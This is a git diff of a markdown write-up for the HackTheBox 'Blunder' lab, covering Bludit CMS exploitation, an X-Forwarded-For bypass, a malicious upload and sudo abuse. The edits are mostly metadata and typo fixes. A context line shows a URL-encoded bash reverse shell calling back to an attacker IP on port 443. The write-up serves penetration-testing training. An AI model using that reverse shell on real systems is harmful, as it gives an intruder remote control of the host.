@@ -1,9 +1,22 @@
 ---
 description: >-
-  Blunder HackTheBox Easy Linux machine writeup covering Bludit CMS
-  exploitation, Bypassing IP Blocking (X-Forwarded-For Header), Directory
-  Traversal Image File Upload (Playing with .htaccess), and abus
+  Blunder HackTheBox Easy Linux machine writeup covering Bludit CMS Exploitation, Bypassing IP
+  Blocking (X-Forwarded-For Header), Directory Traversal Image File Upload (Playing with
+  .htaccess), Abusing sudo privilege (CVE-2019-14287), with practical enumeration,
+  exploitation, foothold, and privilege escalation notes.
 icon: linux
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - linux
+  - easy
+  - blunder
+  - bludit-cms-exploitation
+  - bypassing-ip-blocking-x-forwarded-for-header
+  - abusing-sudo-privilege-cve-2019-14287
+  - penetration-testing
+  - privilege-escalation
 layout:
   width: default
   title:
@@ -19,7 +32,7 @@ layout:
   metadata:
     visible: true
   tags:
-    visible: true
+    visible: false
   actions:
     visible: true
 ---
@@ -37,7 +50,7 @@ layout:
 * Abusing sudo privilege (CVE-2019-14287)
 {% endhint %}
 
-## Reconnaissance:
+## Reconnaissance
 
 **Workspace Setup:**
 
@@ -163,7 +176,7 @@ Relaunch the brute force attack with the custom dictionary:
 
 <figure><img src="../../../.gitbook/assets/image (2465).png" alt=""><figcaption></figcaption></figure>
 
-## Explotation Directory Traversal Image File Upload:
+## Exploitation Directory Traversal Image File Upload:
 
 Once authenticated, this CMS is vulnerable to a **Directory Traversal** type attack allowing the upload of malicious files.
 
@@ -338,7 +351,7 @@ bash -c "bash -i >%26 /dev/tcp/10.10.14.2/443 0>%261"
 
 ```bash
 script /dev/null -c bash
-#contrôle Z
+# Ctrl+Z
 
 stty raw -echo; fg
 reset xterm
